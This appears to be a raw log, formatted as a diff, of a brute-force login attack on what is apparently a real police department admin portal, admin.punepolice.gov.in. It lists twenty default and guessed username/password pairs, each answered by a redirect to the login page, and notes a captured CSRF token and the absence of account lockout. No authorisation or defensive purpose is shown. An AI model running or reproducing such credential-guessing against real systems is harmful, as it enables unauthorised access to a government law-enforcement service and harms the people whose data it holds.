@@ -1,0 +1,22 @@
+=== 1. LOGIN BRUTE FORCE (20 creds, no lockout) ===
+CSRF token: XHjdP2PLYSKNSIorA67JY1t6352l0xTTWPD6S8Cw
+try 1 admin@punepolice.gov.in / admin123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 2 admin@punepolice.gov.in / password -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 3 admin@punepolice.gov.in / Admin@123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 4 admin / admin -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 5 root / root -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 6 test / test123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 7 police / police123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 8 cyber / cyber123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 9 admin@punepolice.gov.in / pune123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 10 info@punepolice.gov.in / info123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 11 admin / admin@123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 12 user / user123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 13 demo / demo -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 14 admin / password123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 15 admin / 12345678 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 16 webadmin / webadmin123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 17 cpune / cpune123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 18 cybercell / cybercell123 -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 19 admin@pune.police / admin@pune -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
+try 20 administrator / administrator -> HTTP/1.1 302 Found Location: https://admin.punepolice.gov.in/login 
